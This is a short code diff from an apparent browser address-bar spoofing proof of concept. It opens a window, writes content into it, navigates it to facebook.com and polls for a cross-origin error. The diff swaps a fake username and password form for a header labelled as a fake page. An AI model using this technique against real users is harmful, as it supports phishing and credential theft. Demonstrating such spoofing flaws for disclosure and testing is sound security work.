@@ -5,11 +5,7 @@
 
   function f() {
     w = window.open("");
-    w.document.body.innerHTML = `<h1>This is not Facebook</h1>
-<input type="text" placeholder="Username" id="username"><br>
-<input type="password" placeholder="Password" id="password"><br>
-<button action="#" method="post">Click me</button>`;
-t.stop();
+    w.document.write('<h1>Spoofed Facebook.com this is a fake page</h1>');
     w.location = "https://facebook.com";
     i = setInterval("try { x = w.location.href; } catch(e) { clearInterval(i); next(); }", 1); 
   }
